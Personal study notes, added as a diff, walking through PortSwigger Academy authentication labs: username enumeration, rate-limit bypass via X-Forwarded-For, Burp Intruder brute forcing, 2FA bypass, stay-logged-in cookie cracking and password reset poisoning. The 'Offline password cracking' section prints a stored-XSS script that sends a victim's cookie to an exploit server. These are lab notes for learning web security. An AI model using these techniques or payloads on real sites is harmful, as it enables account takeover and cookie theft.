@@ -1,0 +1,716 @@
+Info:
+	Vulnerabilities in password-based login
+	https://portswigger.net/web-security/authentication/password-based
+
+
+
+
+
+------------------------Vulnerabilities in password-based authentication------------------------
+
+
+			Username enumeration via different responses:
+
+
+when login  with wrong username and password the page shows "invalid username" so we brute force and obtain the name by : 1) response length differ with other responses 2) using grep-match add "invalid username" and on result u can see the one who is not flaged  (flaged-> "invalid username" = 1 coloumn)
+
+when login using that name with wrong password the page shows "invalid password" so we brute force
+and get the correct password through: status code column 302 or using grep-match
+
+
+
+
+
+
+
+
+
+
+
+			Username enumeration via subtly different responses:
+
+
+here when login with wrong username and password they give us "invalid username or password." regardless of that  the username is correct or password is correct .
+but sometimes they make a mistake when output the string like forget the dot , capitalize first char "Wrong username and password"
+
+so we have two ways to get the correct username and password:
+
+1) get all strings "invalid username and password." for all responses and find the one that differ means the valid username    using grep-extract
+then u will use that valid username and initiate a password brute force attack
+
+2) by response time bc some devs creat a code that checks for the password if its correct when username is valid so  that code is gonna run only when that username is valid which mean the response time is gonna increase  also to increase it we will let the password be very long like 50-100 password length
+then u will use that valid username and initiate a password brute force attack
+
+*the second way is going to use it on the next lab*
+
+
+
+
+
+
+
+
+
+
+
+			Username enumeration via response timing:
+
+
+we are going to use the second way that explained previously 
+but notice that the response give use a string 
+"You have made too many incorrect login attempts. Please try again in 30 minute(s)."
+
+looks there is a rate limit  brute force protection
+
+we can bypass rate limit protection using a some headers (on the folder look at the pic):
+
+one of them called X-Forwarded-For header 
+
+The X-Forwarded-For (XFF) header is an HTTP request header used to identify the original client’s IP address when the request passes through one or more proxies, load balancers, or CDNs.
+
+Why it exists
+
+Normally, a web server only sees the IP address of the last proxy that forwarded the request.
+X-Forwarded-For preserves the real client IP so backend services can know who actually made the request.
+
+so this header have our Ip address which explain the fact that how rate limit protection prevent us to have more attempts on it 
+
+so we will replace its value each time so we will broke its protection which that every time one of the ip's  request 
+
+
+we use a pitchfork payload attack 
+X-forwarded-header: 127.0.0.$1$    numbers payload type from 2 - 103
+username=$name$ our user brute force payload
+
+we can get that valid username by finding those with high response time 
+
+
+then using that username and    x-forwarded  and password to brute force again using pitch fork
+the one with status code 302 is the correct password 
+
+
+
+
+
+
+
+
+			
+			Broken brute-force protection, IP block
+
+we look at the brute protection behavior: 
+we saw that the protection have a counter that block the user's Ip after trying to login 3 times not successfully means on the fourth try but if but when login successfully on fourth try they reset the Ip counter 
+
+MEANS: ip counter reset when login successfully
+so we wanna create a word list that has a wiener and carlos and repeating them as long as password length
+also we wanna create a password list that: contain both the password list given by portswigger and wiener password  and let these wordlist have like first line wiener and second line from password list
+an so on ..
+
+we will use burp suite intruder and use pitchfork attack and then choose both two wordlists and attack
+
+search for status code 302 for carlos user 
+password was : 123456789 for username: carlos
+
+
+
+
+
+
+
+
+
+
+			Username enumeration via account lock
+
+
+
+account lock protection helps prevent brute force attacks on a specific user account
+by limiting the number of login attempts 
+
+
+but account lock can't prevent :
+
+1- credential stuffing attacks
+taking a credentials(users/emails , passwords) from a website and using it on another website because u know people usually use the same credentials on all websites
+so account lock cannot prevent this attack because attacker use pitchfork attack which means
+for each user  he will try one or two login attempts username -> password 
+so he will not exceed the limit that will lock account 
+
+
+2- username enumeration
+we can enumerate usernames by knowing the fact that if u exceed the limit of attempts 
+on valid users it will lock their account but on invalid users there is not account lock on them 
+because they are not exist
+so we can make a brute force attack that exceed login attempts for each user 
+and then see which user was affected by account lock protection
+
+in this lab after user enumerating u found a valid username = ajax
+then we want to know his password 
+to be honest this solution confused me but I'll explain it later 
+now you're gonna password brute force attack and use the provided password list and ajax username 
+if u start the attack:
+u will see different responses with different errors like "invalid username or password", "you have made more login-attempts try after 1 minute" also there is one that has no error so how u gonna find it?
+
+u will use grep-extract and add place where error massage happen 
+then start attack 
+u will notice one of them has no error massage which mean that's the correct password
+wait 1 minute then use ajax username , and that password "master" 
+
+
+
+
+
+
+
+
+
+
+
+
+different between User Rate Limit and Account Lock:
+
+User Rate Limit: Block IP address so you can't:
+
+1) enumerate usernames
+
+2) brute force attack 
+
+3) credentials stuffing attack 
+
+
+ways to bypass:
+
+1) X-Forwarded-for : 127.0.0.$1$   (check other headers in picture)
+
+2) Ip counter reset after a successful login 
+
+3) multiple passwords guessing with a single request. (only when its json format so we can use array)
+
+
+
+Account Locking: Blocking user Account from login for a period of time
+
+prevent brute force attacks on a specific account
+
+but u can do:
+
+1) user enumerating
+
+2) credential stuffing attack
+
+
+
+
+
+
+
+
+
+
+
+
+			Broken brute-force protection, multiple credentials per request:
+
+
+after intercepting the request , found that credential(username , password) were in a json fromat
+so here we can use instead of one password replace it with array of passwords
+to create that array use python 
+copy that array and place it instead of the single value 
+
+{ 
+    "username":"carlos",
+    "password": [ "1234","broAThome",....]
+}
+
+sent that request --> return a response : 302 found /my-account?id=carlos
+
+right click and then request to browser to creat a url then search on it it will redirect u to Carlos's account page
+
+
+
+
+
+
+
+
+
+
+------------------------Vulnerabilities in multi-factor authentication------------------------
+
+
+
+
+
+			2FA simple bypass:
+
+
+after logging they will redirect u to a separate page that asked u to submit verification code 
+but here we think what if instead of going to that page after login we request to go to account page 
+does they will check/verify that u entered verification code or not 
+so fr they didn't verify
+
+
+
+
+
+
+
+
+
+
+
+			2FA broken logic:
+
+
+after logging  the response return a cookie verify = wiener
+this cookie is used to determine which account the user is trying to access
+
+then redirecting u to login2  and they send verification code related to cookie which is related to the specific user name 
+
+then u go to email server and take that code then submit it  they u will login successfully 
+
+so here what there is a logic flaw which is i can edit that cookie on GET login2 with another user
+then the website send code to that victim-user 
+
+so here the logic flaw was u bypassed username-password-login and go directly to submitting MFA-code
+means here the attacker don't need to know user's password , u just need username and mfa-code
+
+now to get mfa-code we wanna brute force attack sniper attack 
+payload type= numbers  
+from 0 to 9999  since its 4 digit 
+max digit 4
+min digit 4
+then start attack 
+one of the result return 302 click right on it -> open response on browser
+
+
+
+
+
+
+
+
+
+
+
+
+			2FA bypass using a brute-force attack:
+
+
+
+suppose u know username and password credentials
+
+after login they asked u for mfa-code  so we don't know mfa-code so we wanna brute force attack
+after notice that  when submitting mfa-code two times wrong the website logout us 
+so the session terminate
+
+mfa-code reset each periodic time 
+
+so we wanna be fast so 
+
+first we wanna solve session problem :
+
+go to settings then session  on session then handler add-rule 
+go to scope tab then add the url-scope including subdomains
+
+then go back to details then  under Rule Actions, click Add > Run a macro.
+Under Select macro click Add to open the Macro Recorder. Select the following 3 requests:
+
+GET /login
+POST /login
+GET /login2
+
+then test it to see its work correctly 
+
+
+now intercept Post Loing2  then send to intruder then choose payload type:numbers  from 0-9999
+max,min digit=4
+Important that u should go resource pool to change concurrent requests to 1
+Because each payload depends on a valid session, and concurrent requests would interfere with each other.
+
+If you use concurrency > 1 (for example 5 requests at the same time), it can become:
+
+Request 1 -> login -> test 0001
+Request 2 -> login -> test 0002
+Request 3 -> login -> test 0003
+Request 4 -> login -> test 0004
+
+Now multiple things can go wrong:
+
+Session collisions: requests may reuse or overwrite cookies/session state.
+Logout race condition: one bad MFA attempt logs the user out while another request is still using the same authenticated flow.
+Macro overlap: Burp runs the login macro for many requests simultaneously, which can break the sequence.
+
+
+
+
+
+------------------------Vulnerabilities in other authentication mechanisms------------------------
+
+
+
+
+			Brute-forcing a stay-logged-in cookie:
+
+
+when logging there is a button called "remember me"/"stay-logged-in"
+so it will generate a cookie  which has a static value results from either:
+username:password  / username:timestamp
+
+so we go to cyberchef and crack station and saw that it was a combination of Base64(username:Md5Hash(password))
+
+
+so after knowing it we can use any account by just brute forcing password of that user
+
+so we will set the id =carlos && set-cookie: Base64(username:Md5Hash(password))
+
+go to payload processing add rules:
+
+Hash->Md5
+prefix carlos:
+encode->Base64
+then start brute force 
+
+the one that has 200 status code /update-email input means successfully logged in
+
+
+Even if the attacker is not able to create their own account, they may still be able to exploit this vulnerability. Using the usual techniques, such as XSS, an attacker could steal another user's "remember me" cookie and deduce how the cookie is constructed from that. If the website was built using an open-source framework, the key details of the cookie construction may even be publicly documented.
+
+In some rare cases, it may be possible to obtain a user's actual password in cleartext from a cookie, even if it is hashed. Hashed versions of well-known password lists are available online, so if the user's password appears in one of these lists, decrypting the hash can occasionally be as trivial as just pasting the hash into a search engine. This demonstrates the importance of salt in effective encryption.
+
+
+
+
+
+
+			Offline password cracking:
+
+
+here we know that stay-logged-in cookie can be brute force but suppose we can't find it after brute
+
+notice that comment blog functionality has a stored xss vuln so we can get carlos cookie :
+
+<script>
+document.location='http://exploitServer/'+doucment.cookie
+</script>
+
+so look at access logs u will see  a get request that has secret cookie and stay-loggedin cookie
+
+after dehashing it we know the password 
+
+
+
+
+
+
+
+
+
+
+
+			Password reset broken logic:
+
+
+there are two types of reset password implementation:
+
+1- sending password via email
+
+webapp sends new password to ur email
+
+but its not recommended because maybe its on insecure channel so can counter MITM attack
+also some users their gmail account on many devices
+
+
+2- resetting password via URL
+
+its more secure if and only if:
+
+a)the parameter was not clear and attacker can't understand it or guess it
+b) website must validate token:
+	check if its not expired
+	check if its related to the user who request rest password
+	delete it and destroy it after process end
+	also validate token in both get reset password page , submitting reset form  
+
+
+LAB Solution:
+so here in our lab 
+the broken logic in password reset functionality is :
+	the server validate token only in get request but when submitting the reset form 
+	server doesn't check so we can easily change username to whatever we want and change password
+
+
+
+
+
+
+
+
+
+
+
+			Password reset poisoning:
+
+
+attack happens when an attacker can manipulate a vulnerable website into generating 
+a password rest link points to a domain under their control 
+
+
+to understand it we must first know how password reset logic work:
+
+1- the user enters their username or email and submit a password reset request 
+
+2- the website checks that this user exist, then generate a temporal unique high entropy token 
+
+3- and associated it with related user 
+
+4- website generate a password rest link to change his password which consists of:
+
+  http://Vuln-Web.com/reset/?token=qwe123maq.. 
+
+and send it to email address for that user 
+
+5- when user clicks the link , the website check if the token is valid and uses it to determine which account is being reset. If everything is as expected, the user is given the option to enter a new password. Finally, the token is destroyed.
+
+
+now where Password reset poisoning happens:
+
+If the URL that is sent to the user is dynamically generated based on controllable input, such as the Host header, it may be possible to construct a password reset poisoning attack as follows:
+
+a- send  a password reset request with the victim's username then intercept the request
+
+b- change the host header with ur domain name
+
+the website generate a token related to victim user and generate a linke for change password 
+which contain the attacker's domain server concatenated with /reset?victim_token=dqwld1
+
+  http://Attacker's Domain/reset/?token=qwe123maq..  
+
+c- when victim click the link  he sends a request to attacker's domain server
+
+b- attacker takes the token and send a request 
+https://original-Host/reset/?token=victim's token
+
+d- changing victim's password  
+
+
+
+
+
+
+
+
+
+
+			Basic password reset poisoning:
+
+
+in this lab  click forget password and intercept it.
+then submit the username=wiener 
+
+if u go to email client u will notice that the link for changing the password has a host header value and a forgot-password-token 
+
+continue the process for password changing 
+
+
+now do it again but for carlos user  and change host header with you're exploit domain server 
+what will happen here is the website gonna generate a link that consists of ur domain name /forgot-password/?forgot-password-token=adqwdqwdwq2
+
+when victim open reset link  he will send a Get request to you're domain name having his secret token
+
+now u take that token and send it to repeater on Burp
+GET /forgot-password/?forgot-password-token=asdqdwqd
+HOST: original-host's value 
+...
+...
+......
+
+click right -> request on browser->current session 
+
+and here we go ^-^  we got a changing user password page for the victim user which is carlos user
+
+
+
+
+
+
+
+
+
+
+			password reset poisoning via middleware:
+
+
+here same idea but notice that when changing host header to our exploit domain server
+it shows " resource not found"
+so how we gonna do it ?
+
+using X-Forwarded-Host
+
+X-Forwarded-Host is a header that some backends trust to determine the original host requested by the client.
+
+Attackers use it when:
+
+the frontend blocks changing the Host header,
+but the backend still trusts X-Forwarded-Host.
+
+This can make the backend generate links or process requests using the attacker’s domain, leading to issues like password reset poisoning or cache poisoning.
+
+
+so 
+
+X-Forwarded-Host: domain name
+
+
+
+
+
+
+
+
+
+
+
+
+
+			Lab: Password brute-force via password change
+
+
+
+after login and go to my-account page 
+
+we wanna change our password and see the behavior of the website:
+
+
+current Password  | Password new-1   | Password new-2
+
+   F	   		  T         	     T          LOGOUT
+ 
+   F       		  T                  F        	Current password is incorrect
+
+   T       		  T		     T	        Password changed successfully!
+
+   T       		  T		     F	        New passwords do not match	
+
+
+
+So we will take this:
+
+    F         T       F	        Current password is incorrect
+
+    T         T	      F 	New passwords do not match	
+
+
+
+we are now gonna brute force Carlos's password :
+using his username
+
+go to intruder -> click add to current password value 
+
+-> paste the candidate passwords -> go to settings -> grep-match ->add "New passwords do not match"
+
+
+so when starting the attack , one of the request will be flagged with 
+that massage "New passwords do not match"
+
+
+
+
+
+
+
+
+
+
+=======================FULL WALK THROUGH=======================
+
+User name Enumeration:-
+
+1) invalid User name / invalid password   -> grep match
+
+2) invalid Username or password. / invalid Username or password -> grep extract (error massage)
+
+3) invalid Username or password  -> depending on response time -> set a long password so the valid user name will take time to process 
+
+
+
+
+User Rate Limit:-
+
+1) X-Forwarded-for : 127.0.0.$1$   (check other headers in picture)
+
+2) Ip counter reset after a successful login  (don't forget to set concurrent threads=1)
+
+3) multiple passwords guessing with a single request. (only when its json format so we can use array)
+
+
+
+
+
+Account Locking: Blocking user Account from login for a period of time
+
+prevent brute force attacks on a specific account
+
+but u can do:
+
+1) user enumerating  (suppose they block us after 3rd attempt so we will try like 4 login attempts for each user  , the valid user will show a massage that he got blocked.)
+
+2) credential stuffing attack
+
+
+
+================================================================
+=======================FULL WALK THROUGH=======================
+	(MFA)
+
+1) If the user is first prompted to enter a password, and then prompted to enter a verification code on a separate page, the user is effectively in a "logged in" state before they have entered the verification code. so he can just skip that page and go to like home/my-account page
+
+
+2) login1 ->set-cookie: account=wiener ->login2 change account=carlos -> brute force mfa-token
+
+
+3) each 3 wrong attempts for submitting mfa-code we got logged out so we need to session handling 
+
+================================================================
+=======================FULL WALK THROUGH=======================
+
+1) remember me button -> remember-me token (combination of "username:password"/"username:timestamp") 
+brute forcing user's password and use each password to create the remember-me token 
+remember-me token creation: 
+go to payload processing add rules:
+
+Hash->Md5
+prefix carlos:
+encode->Base64
+then start brute force 
+
+
+
+2) cannot find the password using the previous step so -> after searching we find stored xss on comment blog functionality 
+using document.location to let victim send his cookie to our domain server
+
+
+3) password reset/Forgot button :-
+
+a) website checked token in GET /reset request but when submitting it POST request  it didn't check so we change the username to carlos and change the password 
+
+
+b) Password reset Poisoning:- check if url link for changing password is generated dynamically means to create that url ,website used 
+user input controlled like Host header ,, so here we change Host header to point to our domain and then that user when click link 
+will send a request to our domain server having his token so we take his token and use it to change his password by visit the real change password link 
+
+
+c) Password reset Poisoning:- now if Host header blocked try x-forwarded-host which tell backend that this is the one u will use it to 
+create url password change link
+
+
+================================================================
+
+
+
+
+
+
+
+
+
